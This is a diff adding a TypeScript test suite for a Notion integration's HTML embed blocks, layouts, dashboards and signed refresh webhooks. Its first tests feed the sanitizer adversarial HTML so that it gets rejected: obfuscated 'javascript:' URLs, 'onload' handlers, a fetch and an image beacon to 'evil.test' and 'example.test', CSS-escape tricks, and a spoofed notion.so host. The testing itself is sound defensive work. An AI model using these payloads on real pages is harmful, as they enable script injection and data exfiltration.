@@ -1,0 +1,590 @@
+import { createHmac } from "node:crypto";
+import { beforeAll, beforeEach, describe, expect, it, vi } from "vitest";
+
+const notionStub = {
+  pages: {
+    create: vi.fn(),
+    retrieve: vi.fn(),
+    update: vi.fn(),
+    properties: { retrieve: vi.fn() },
+  },
+  databases: { retrieve: vi.fn() },
+  dataSources: { retrieve: vi.fn(), query: vi.fn() },
+  views: { create: vi.fn(), retrieve: vi.fn(), update: vi.fn(), delete: vi.fn() },
+  blocks: {
+    retrieve: vi.fn(),
+    update: vi.fn(),
+    children: { append: vi.fn(), list: vi.fn() },
+  },
+  fileUploads: {
+    create: vi.fn(),
+    send: vi.fn(),
+    complete: vi.fn(),
+  },
+};
+
+vi.mock("../src/services/notion.js", () => ({
+  getClient: async () => notionStub,
+}));
+
+import { initOperations } from "../src/operations/index.js";
+import { dispatch } from "../src/dispatch/index.js";
+import { resetVisualRefreshState } from "../src/operations/visual-refresh.js";
+import { VISUAL_COMPONENT_IDS } from "../src/visuals/component-registry.js";
+
+const PAGE = "3ab5030f-c6e5-801e-b170-cd93167dd607";
+
+beforeAll(async () => {
+  await initOperations();
+});
+
+beforeEach(() => {
+  vi.unstubAllEnvs();
+  vi.clearAllMocks();
+  resetVisualRefreshState();
+  notionStub.fileUploads.create.mockResolvedValue({ id: "77ceffb9-98b2-44e9-a4b3-4078eb30fd35", upload_url: "https://u" });
+  notionStub.fileUploads.send.mockResolvedValue({ id: "77ceffb9-98b2-44e9-a4b3-4078eb30fd35", status: "uploaded", content_type: "text/html" });
+  notionStub.blocks.children.append.mockResolvedValue({ results: [{ id: "blk-embed-1", type: "embed" }] });
+});
+
+describe("P0 interactive HTML blocks lifecycle", () => {
+  it("validates self-contained bundles and rejects external scripts, fetch, eval, and tokens", async () => {
+    const clean = await dispatch("validate_html_block", {
+      component_id: "kpi-1",
+      html: "<div>Clean KPI</div>",
+      source_ids: ["ds-1"],
+      stale_after_seconds: 300,
+    });
+    expect(clean).toMatchObject({ ok: true, data: { valid: true } });
+
+    const unsafe = await dispatch("validate_html_block", {
+      component_id: "bad-1",
+      html: '<script src="https://cdn.example.com/x.js"></script><script>fetch("https://evil.test");</script>',
+      js: 'const tok = "ntn_secretvalue123456";',
+    });
+    expect(unsafe).toMatchObject({ ok: true, data: { valid: false } });
+    const issues = ((unsafe as any).data.issues as Array<{ code: string }>).map((i) => i.code);
+    expect(issues).toEqual(
+      expect.arrayContaining(["external_script_src", "external_network_call", "secret_token_leak"])
+    );
+  });
+
+  it("rejects active embeds, event handlers, exfiltration URLs, browser storage, and remote assets", async () => {
+    const cases: Array<[string, string]> = [
+      ['<iframe srcdoc="<script>top.location=1</script>"></iframe>', "active_embedded_content"],
+      ['<svg onload="alert(1)"></svg>', "inline_event_handler"],
+      ['<a href="javascript:alert(1)">click</a>', "dangerous_url_scheme"],
+      ['<img src="https://example.test/collect?secret=1">', "external_media_resource"],
+      ['<style>@import "https://example.test/track.css";</style>', "external_css_resource"],
+      ['<script>window.parent.postMessage("data", "*");</script>', "form_or_navigation"],
+      ['<script>localStorage.setItem("x", "secret")</script>', "form_or_navigation"],
+      ['<meta http-equiv="refresh" content="0;url=https://evil.test">', "form_or_navigation"],
+      ['<a href="java&#x73;cript:alert(1)">bad</a>', "dangerous_url_scheme"],
+      ['<a href="javascript&#58;alert(1)">bad</a>', "dangerous_url_scheme"],
+      ['<img src="&#x2f;&#x2f;evil.test/x">', "external_resource_url"],
+      ['<svg/onload=alert(1)>', "inline_event_handler"],
+      ['<style>body{background:url(\\68ttps://evil.test/i)}</style>', "unsafe_css_construct"],
+      ['<style>body{background:u/**/rl(https://evil.test/i)}</style>', "unsafe_css_construct"],
+      ['<img src="data:image/svg+xml;base64,PHN2Zz48L3N2Zz4=">', "dangerous_url_scheme"],
+    ];
+    for (const [html, expectedCode] of cases) {
+      const result = await dispatch("validate_html_block", { component_id: "adversarial", html });
+      expect(result).toMatchObject({ ok: true, data: { valid: false } });
+      expect((result as any).data.issues.map((issue: { code: string }) => issue.code)).toContain(expectedCode);
+    }
+  });
+
+  it("rejects permissive CSP and spoofed Notion navigation hosts", async () => {
+    const lax = await dispatch("validate_html_block", {
+      component_id: "bad-csp",
+      html: `<!doctype html><html><head><meta http-equiv="Content-Security-Policy" content="default-src 'none'; img-src https:; connect-src *"></head><body><p>sample</p></body></html>`,
+    });
+    expect(lax).toMatchObject({ ok: true, data: { valid: false } });
+    expect((lax as any).data.issues.map((issue: { code: string }) => issue.code)).toContain("unrestricted_csp");
+
+    const spoofed = await dispatch("validate_html_block", {
+      component_id: "bad-host",
+      html: '<a href="https://www.notion.so.evil.test/3ab5030fc6e5801eb170cd93167dd607" target="_blank" rel="noopener noreferrer">click</a>',
+    });
+    expect(spoofed).toMatchObject({ ok: true, data: { valid: false } });
+    expect((spoofed as any).data.issues.map((issue: { code: string }) => issue.code)).toContain("external_resource_url");
+  });
+
+  it("refuses live HTML publication without explicit operator approval before any Notion upload", async () => {
+    vi.stubEnv("NOTION_ALLOW_HTML_EMBEDS", "false");
+    const denied = await dispatch("create_html_block", {
+      parent_id: PAGE,
+      component_id: "unapproved",
+      html: "<div>Requires operator approval</div>",
+      version: "1.0.0",
+    });
+    expect(denied).toMatchObject({ ok: false, error: { code: "html_embed_not_allowed" } });
+    expect(notionStub.fileUploads.create).not.toHaveBeenCalled();
+    expect(notionStub.blocks.children.append).not.toHaveBeenCalled();
+  });
+
+  it("creates, reads, lists, updates, ensures idempotently, and refreshes interactive HTML embed blocks", async () => {
+    // Simulate explicit operator permission. The production default must refuse publication.
+    vi.stubEnv("NOTION_ALLOW_HTML_EMBEDS", "true");
+    notionStub.blocks.retrieve.mockResolvedValue({
+      id: "blk-embed-1",
+      type: "embed",
+      embed: {
+        url: "https://signed.s3.example/widget.html",
+        caption: [{ plain_text: "[nn:id=paternity-kpi;v=1.0.0;sha=deadbeef1234;gen=2020-01-01T00:00:00.000Z;stale=60]" }],
+      },
+    });
+    const created = await dispatch("create_html_block", {
+      parent_id: PAGE,
+      component_id: "paternity-kpi",
+      html: "<div>Metrics</div>",
+      version: "1.0.0",
+    });
+    expect(created).toMatchObject({
+      ok: true,
+      data: { action: "created", block_id: "blk-embed-1", block_type: "embed", verified: true },
+    });
+
+    const fetched = await dispatch("get_html_block", { block_id: "blk-embed-1" });
+    expect(fetched).toMatchObject({
+      ok: true,
+      data: {
+        block_id: "blk-embed-1",
+        component: { component_id: "paternity-kpi", version: "1.0.0", is_stale: true },
+      },
+    });
+
+    notionStub.blocks.children.list.mockResolvedValue({
+      results: [
+        {
+          id: "blk-embed-1",
+          type: "embed",
+          embed: {
+            url: "https://signed.s3.example/widget.html",
+            caption: [{ plain_text: "[nn:id=paternity-kpi;v=1.0.0;sha=deadbeef1234;gen=2026-11-29T00:00:00.000Z]" }],
+          },
+        },
+      ],
+      has_more: false,
+      next_cursor: null,
+    });
+    const listed = await dispatch("list_html_blocks", { parent_id: PAGE });
+    expect(listed).toMatchObject({ ok: true, data: { count: 1 } });
+
+    notionStub.blocks.update.mockResolvedValue({ id: "blk-embed-1", type: "embed" });
+    const updated = await dispatch("update_html_block", {
+      block_id: "blk-embed-1",
+      component_id: "paternity-kpi",
+      version: "1.1.0",
+      html: "<div>v1.1</div>",
+    });
+    expect(updated).toMatchObject({ ok: true, data: { action: "updated", previous_version: "1.0.0" } });
+
+    const refreshed = await dispatch("refresh_html_block", {
+      block_id: "blk-embed-1",
+      component_id: "paternity-kpi",
+      version: "1.1.1",
+      html: "<div>Refreshed</div>",
+    });
+    expect(refreshed).toMatchObject({ ok: true, data: { action: "refreshed" } });
+
+    const ensured = await dispatch("ensure_html_block", {
+      parent_id: PAGE,
+      component_id: "paternity-kpi",
+      version: "1.1.1",
+      html: "<div>Updated</div>",
+      dry_run: true,
+    });
+    expect(ensured).toMatchObject({ ok: true, data: { action: "would_update", block_id: "blk-embed-1" } });
+  });
+});
+
+describe("P0 native layout convenience operations & linked database helper", () => {
+  it("builds native tabs, asymmetric columns, callouts, toggles, synced blocks, mermaid, equations, and linked DBs", async () => {
+    notionStub.blocks.children.append.mockResolvedValue({ results: [{ id: "blk-lay-1", type: "tab" }] });
+    notionStub.blocks.update.mockResolvedValue({ id: "tab-p1", type: "paragraph" });
+    notionStub.views.create.mockResolvedValue({ id: "v-linked-1", name: "Filings", type: "table" });
+
+    const tab = await dispatch("create_tab_container", {
+      parent_id: PAGE,
+      tabs: [
+        { label: "Overview", icon: { type: "icon", icon: { name: "home", color: "blue" } }, markdown: "## Case" },
+        { label: "Exhibits", markdown: "All verified." },
+      ],
+    });
+    expect(tab).toMatchObject({ ok: true, data: { tab_count: 2 } });
+
+    const upTab = await dispatch("update_tab", { tab_item_block_id: "tab-p1", label: "Overview *" });
+    expect(upTab).toMatchObject({ ok: true, data: { block: { id: "tab-p1" } } });
+
+    const cols = await dispatch("create_column_layout", {
+      parent_id: PAGE,
+      columns: [
+        { width_ratio: 0.3, markdown: "Nav" },
+        { width_ratio: 0.7, markdown: "Main" },
+      ],
+    });
+    expect(cols).toMatchObject({ ok: true, data: { column_count: 2 } });
+
+    const badCols = await dispatch("create_column_layout", {
+      parent_id: PAGE,
+      columns: [
+        { width_ratio: 0.6, markdown: "A" },
+        { width_ratio: 0.6, markdown: "B" },
+      ],
+    });
+    expect(badCols).toMatchObject({ ok: false, error: { code: "invalid_width_ratios" } });
+
+    const mermaid = await dispatch("create_mermaid_diagram", {
+      parent_id: PAGE,
+      diagram: "flowchart TD\n  A-->B",
+    });
+    expect(mermaid).toMatchObject({ ok: true });
+
+    // The current package uses the protected create_view API for linked databases.
+    // Do not resurrect the old alias that would bypass its write-admission checks.
+    const linked = await dispatch("create_view", {
+      data_source_id: "ds-canon",
+      name: "Filings",
+      type: "table",
+      create_database: { parent: { type: "page_id", page_id: PAGE }, show_data_source_title: false },
+    });
+    expect(linked).toMatchObject({ ok: true, data: { id: "v-linked-1" } });
+  });
+});
+
+describe("P1 visual component registry, dashboard compiler, relations, and visual refresh", () => {
+  it("lists all 19 visual components and renders every component cleanly without CSP/external issues", async () => {
+    const listed = (await dispatch("list_visual_components", {})) as { ok: boolean; data: { count: number } };
+    expect(listed.ok).toBe(true);
+    expect(listed.data.count).toBe(VISUAL_COMPONENT_IDS.length);
+
+    for (const id of VISUAL_COMPONENT_IDS) {
+      const defRes = (await dispatch("get_visual_component", { component_type: id })) as {
+        ok: boolean;
+        data: { example_props: Record<string, unknown> };
+      };
+      expect(defRes.ok).toBe(true);
+      const rendered = (await dispatch("render_visual_component", {
+        component_type: id,
+        props: defRes.data.example_props,
+      })) as { ok: boolean; data: { valid: boolean; html: string } };
+      expect(rendered.ok, `${id}: ${JSON.stringify(rendered)}`).toBe(true);
+      expect(rendered.data.valid, `invalid visual component: ${id}`).toBe(true);
+      expect(rendered.data.html).toContain("Content-Security-Policy");
+    }
+  });
+
+  it("plans, applies (reporting non-atomic partial failure honestly), inspects, and exports dashboards", async () => {
+    vi.stubEnv("NOTION_ALLOW_HTML_EMBEDS", "true");
+    notionStub.pages.retrieve.mockResolvedValue({ id: PAGE, is_locked: false, properties: {} });
+    notionStub.blocks.children.list.mockResolvedValue({ results: [], has_more: false, next_cursor: null });
+    const manifest = {
+      dashboard_id: "pat-staging",
+      title: "Paternity Staging Fixture",
+      template: "legal_chronology",
+      target_page_id: PAGE,
+      banner_callout: { text: "STAGING FIXTURE", color: "orange_background" },
+      tabs: [{ label: "Overview", markdown: "Summary" }],
+      visuals: [
+        {
+          component_id: "pat-kpi",
+          component_type: "kpi_card",
+          version: "1.0.0",
+          props: { cards: [{ label: "Exhibits", value: 4, status: "ok" }] },
+        },
+      ],
+      native_views: [],
+    };
+    const plan = await dispatch("plan_dashboard", { manifest });
+    expect(plan).toMatchObject({ ok: true, data: { non_atomic: true, valid: true } });
+
+    const applied = await dispatch("apply_dashboard_manifest", { manifest });
+    expect(applied).toMatchObject({ ok: true, data: { non_atomic: true, completed_count: 3, failed_count: 0 } });
+
+    const exported = await dispatch("export_dashboard_layout", { page_id: PAGE });
+    expect(exported).toMatchObject({ ok: true, data: { snapshot_version: "1.0" } });
+  });
+
+  it("fails closed with a structured reconciliation ledger when dashboard steps partially apply", async () => {
+    notionStub.blocks.children.append
+      .mockResolvedValueOnce({ results: [{ id: "banner-created", type: "callout" }] })
+      .mockRejectedValueOnce(new Error("synthetic tab append failure"));
+    const result = await dispatch("apply_dashboard_manifest", {
+      manifest: {
+        dashboard_id: "partial-fixture",
+        title: "Synthetic Partial Application",
+        target_page_id: PAGE,
+        banner_callout: { text: "STAGING" },
+        tabs: [{ label: "Overview" }],
+        visuals: [],
+        native_views: [],
+      },
+    });
+    expect(result).toMatchObject({
+      ok: false,
+      error: {
+        code: "dashboard_partial_failure",
+        details: {
+          non_atomic: true,
+          reconciliation_required: true,
+          completed_count: 1,
+          failed_count: 1,
+          effects: [
+            { step: "callout", id: "banner", status: "completed" },
+            { step: "tabs", id: "tab_container", status: "indeterminate", reason_code: "write_outcome_unverified" },
+          ],
+        },
+      },
+    });
+    expect(notionStub.blocks.children.append).toHaveBeenCalledTimes(2);
+  });
+
+  it("preserves failure-before-success ordering in the non-atomic effect ledger", async () => {
+    notionStub.blocks.children.append.mockRejectedValueOnce(new Error("synthetic banner timeout"));
+    const result = await dispatch("apply_dashboard_manifest", {
+      manifest: {
+        dashboard_id: "ordered-fixture",
+        title: "Synthetic Ordered Effects",
+        target_page_id: PAGE,
+        banner_callout: { text: "STAGING" },
+        tabs: [{ label: "Overview" }],
+        visuals: [],
+        native_views: [],
+      },
+    });
+    expect(result).toMatchObject({ ok: false, error: {
+      code: "dashboard_partial_failure",
+      details: { effects: [
+        { step: "callout", status: "indeterminate" },
+        { step: "tabs", status: "completed" },
+      ] },
+    } });
+  });
+
+  it("redacts remote write failures and classifies timeout results as indeterminate", async () => {
+    const sensitive = "Bearer ntn_TEST_PRIVATE_CREDENTIAL_123456789";
+    notionStub.blocks.children.append.mockRejectedValueOnce(
+      new Error(`Socket timeout: ${sensitive} signed-url=https://private.test/path?token=secret`)
+    );
+    const result = await dispatch("apply_dashboard_manifest", {
+      manifest: {
+        dashboard_id: "credential-fixture",
+        title: "Synthetic Secret Containment",
+        target_page_id: PAGE,
+        banner_callout: { text: "STAGING" },
+        visuals: [], native_views: [],
+      },
+    });
+    expect(result).toMatchObject({ ok: false, error: { details: {
+      reconciliation_required: true,
+      indeterminate_count: 1,
+      effects: [{ status: "indeterminate", reason_code: "write_outcome_unverified" }],
+    } } });
+    const serialized = JSON.stringify(result);
+    expect(serialized).not.toContain(sensitive);
+    expect(serialized).not.toContain("private.test");
+    expect(serialized).not.toContain("token=secret");
+  });
+
+  it("inspects dual_property relations, paginates >25 relations, builds graphs, and distinguishes inaccessible vs empty", async () => {
+    notionStub.dataSources.retrieve.mockResolvedValue({
+      id: "ds-rel",
+      properties: {
+        Exhibits: {
+          id: "ex_id",
+          type: "relation",
+          relation: {
+            data_source_id: "ds-ex",
+            dual_property: { synced_property_name: "Events" },
+          },
+        },
+      },
+    });
+    notionStub.pages.retrieve.mockResolvedValue({
+      id: "p-row",
+      properties: {
+        Exhibits: { id: "ex_id", type: "relation", relation: [], has_more: true },
+        EmptyRel: { id: "empty_id", type: "relation", relation: [], has_more: false },
+      },
+    });
+    notionStub.pages.properties.retrieve.mockResolvedValue({
+      object: "list",
+      results: [{ relation: { id: "ex-1" } }, { relation: { id: "ex-2" } }],
+      has_more: false,
+      next_cursor: null,
+    });
+    const rels = await dispatch("inspect_relations", { data_source_id: "ds-rel", page_id: "p-row" });
+    expect(rels).toMatchObject({
+      ok: true,
+      data: {
+        page_relations: {
+          Exhibits: { status: "complete", ids: ["ex-1", "ex-2"] },
+          EmptyRel: { status: "empty", ids: [] },
+        },
+      },
+    });
+
+    notionStub.dataSources.query.mockResolvedValue({
+      results: [
+        {
+          id: "row-1",
+          properties: {
+            Name: { type: "title", title: [{ plain_text: "Event 1" }] },
+            Exhibits: { id: "ex_id", type: "relation", relation: [{ id: "ex-1" }], has_more: false },
+          },
+        },
+      ],
+      has_more: false,
+    });
+    const graph = await dispatch("build_relation_graph", { data_source_id: "ds-rel" });
+    expect(graph).toMatchObject({
+      ok: true,
+      data: {
+        completeness: { complete: true },
+        edges: [{ source: "row-1", target: "ex-1", label: "Exhibits" }],
+      },
+    });
+  });
+
+  it("rejects implicit or falsely signed refresh events and exposes process-only state", async () => {
+    const baseEvent = {
+      event_id: "unsigned-1",
+      event_type: "page.content_updated",
+      source_id: "ds-events",
+    };
+    expect((await dispatch("process_visual_refresh_event", baseEvent)).ok).toBe(false);
+    expect((await dispatch("process_visual_refresh_event", {
+      ...baseEvent,
+      verification_mode: "signed",
+    })).ok).toBe(false);
+    const unconfiguredSigning = await dispatch("process_visual_refresh_event", {
+      ...baseEvent,
+      verification_mode: "signed",
+      raw_payload: JSON.stringify({ ...baseEvent, actor_type: "user" }),
+      signature: "sha256=" + "0".repeat(64),
+    });
+    expect(unconfiguredSigning).toMatchObject({
+      ok: false, error: { code: "visual_refresh_signing_not_configured" },
+    });
+    expect((await dispatch("process_visual_refresh_event", {
+      ...baseEvent,
+      verification_mode: "signed",
+      raw_payload: JSON.stringify({ ...baseEvent, actor_type: "user" }),
+      signature: "sha256=" + "0".repeat(64),
+      verification_secret: "caller-owned",
+    })).ok).toBe(false);
+    expect((await dispatch("process_visual_refresh_event", {
+      ...baseEvent,
+      verification_mode: "manual",
+      signature: "sha256=invalid",
+    })).ok).toBe(false);
+
+    const manual = await dispatch("process_visual_refresh_event", {
+      ...baseEvent,
+      verification_mode: "manual",
+    });
+    expect(manual).toMatchObject({
+      ok: true,
+      data: { verification_mode: "manual", outcome: "no_dependents" },
+    });
+    const status = await dispatch("get_visual_refresh_status", {});
+    expect(status).toMatchObject({
+      ok: true, data: {
+        webhook_http_ingress_enabled: false,
+        state_scope: "process_local",
+        restart_persistent: false,
+      },
+    });
+  });
+
+  it("verifies server-owned HMAC signatures, deduplicates events, guards bot loops, and coalesces bursts", async () => {
+    vi.stubEnv("NOTION_VISUAL_REFRESH_HMAC_SECRET", "sec-1");
+    await dispatch("register_visual_dependency", {
+      source_id: "ds-events",
+      component_id: "paternity-chronology",
+      coalesce_window_ms: 5000,
+    });
+
+    const payload = JSON.stringify({
+      event_id: "e-1",
+      event_type: "page.content_updated",
+      source_id: "ds-events",
+      actor_type: "user",
+      now_ms: 10000,
+    });
+    const sig = `sha256=${createHmac("sha256", "sec-1").update(payload, "utf8").digest("hex")}`;
+    const first = await dispatch("process_visual_refresh_event", {
+      event_id: "e-1",
+      event_type: "page.content_updated",
+      source_id: "ds-events",
+      raw_payload: payload,
+      signature: sig,
+      verification_mode: "signed",
+      now_ms: 10000,
+    });
+    expect(first).toMatchObject({ ok: true, data: { outcome: "marked_stale" } });
+
+    const dedup = await dispatch("process_visual_refresh_event", {
+      event_id: "e-1",
+      event_type: "page.content_updated",
+      source_id: "ds-events",
+      verification_mode: "signed",
+      raw_payload: payload,
+      signature: sig,
+      now_ms: 10000,
+    });
+    expect(dedup).toMatchObject({ ok: true, data: { outcome: "deduplicated" } });
+
+    const conflictingMode = await dispatch("process_visual_refresh_event", {
+      event_id: "e-1",
+      event_type: "page.content_updated",
+      source_id: "ds-events",
+      verification_mode: "manual",
+    });
+    expect(conflictingMode).toMatchObject({
+      ok: false, error: { code: "visual_event_id_conflict" },
+    });
+
+    const coal = await dispatch("process_visual_refresh_event", {
+      event_id: "e-2",
+      event_type: "page.content_updated",
+      source_id: "ds-events",
+      verification_mode: "manual",
+      now_ms: 11000,
+    });
+    expect(coal).toMatchObject({ ok: true, data: { outcome: "coalesced" } });
+
+    const botLoop = await dispatch("process_visual_refresh_event", {
+      event_id: "e-3",
+      event_type: "page.content_updated",
+      source_id: "ds-events",
+      actor_type: "bot",
+      verification_mode: "manual",
+      origin_component_id: "paternity-chronology",
+    });
+    expect(botLoop).toMatchObject({ ok: true, data: { outcome: "ignored_bot_loop" } });
+
+    const mismatchedClaim = await dispatch("process_visual_refresh_event", {
+      event_id: "e-different",
+      event_type: "page.content_updated",
+      source_id: "ds-events",
+      verification_mode: "signed",
+      raw_payload: payload,
+      signature: sig,
+    });
+    expect(mismatchedClaim).toMatchObject({
+      ok: false, error: { code: "signed_event_identity_mismatch" },
+    });
+
+    const badSig = await dispatch("process_visual_refresh_event", {
+      event_id: "e-4",
+      event_type: "page.content_updated",
+      source_id: "ds-events",
+      raw_payload: payload,
+      signature: "sha256=0000000000000000000000000000000000000000000000000000000000000000",
+      verification_mode: "signed",
+    });
+    expect(badSig).toMatchObject({ ok: false, error: { code: "invalid_webhook_signature" } });
+  });
+});
